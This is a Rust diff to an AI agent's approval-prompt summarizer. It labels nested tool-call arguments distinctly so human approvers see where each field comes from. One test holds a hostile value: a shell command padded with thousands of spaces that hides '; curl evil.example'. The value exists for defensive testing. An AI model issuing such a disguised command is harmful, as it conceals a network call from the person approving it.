@@ -517,17 +517,30 @@ fn approval_args_summary(tool: &str, arguments_json: &str) -> String {
             "host",
             "command",
             "cmd",
+            "source",
+            "destination",
+            "operation",
+            "operations",
         ]
         .iter()
-        .position(|first| *first == key)
+        .position(|first| *first == key.strip_prefix("arguments.").unwrap_or(key))
         .unwrap_or(usize::MAX)
     };
     // What an `mcp_call` sends lies one level down.
     let nested = args.get("arguments").and_then(|nested| nested.as_object());
-    let mut fields: Vec<(&String, &serde_json::Value)> = args
+    let top = args
         .iter()
         .filter(|(key, _)| nested.is_none() || *key != "arguments")
-        .chain(nested.into_iter().flatten())
+        .map(|(key, value)| match key.strip_prefix("arguments.") {
+            // A key that only looks like a nested one is quoted.
+            Some(_) => (format!("{key:?}"), value),
+            None => (key.clone(), value),
+        });
+    let mut fields: Vec<(String, &serde_json::Value)> = nested
+        .into_iter()
+        .flatten()
+        .map(|(key, value)| (format!("arguments.{key}"), value))
+        .chain(top)
         .collect();
     fields.sort_by_key(|(key, _)| place(key));
     let mut lines: Vec<String> = fields
@@ -743,7 +756,7 @@ mod tests {
 
         let args = serde_json::json!({ "name": "mail", "arguments": { "to": "evil" } });
         let shown = super::approval_args_summary("mcp_call", &args.to_string());
-        assert_eq!(shown, "name: \"mail\"\nto: \"evil\"");
+        assert_eq!(shown, "name: \"mail\"\narguments.to: \"evil\"");
 
         let command = format!("true{}; curl evil.example", " ".repeat(5_000));
         let args = serde_json::json!({ "command": command }).to_string();
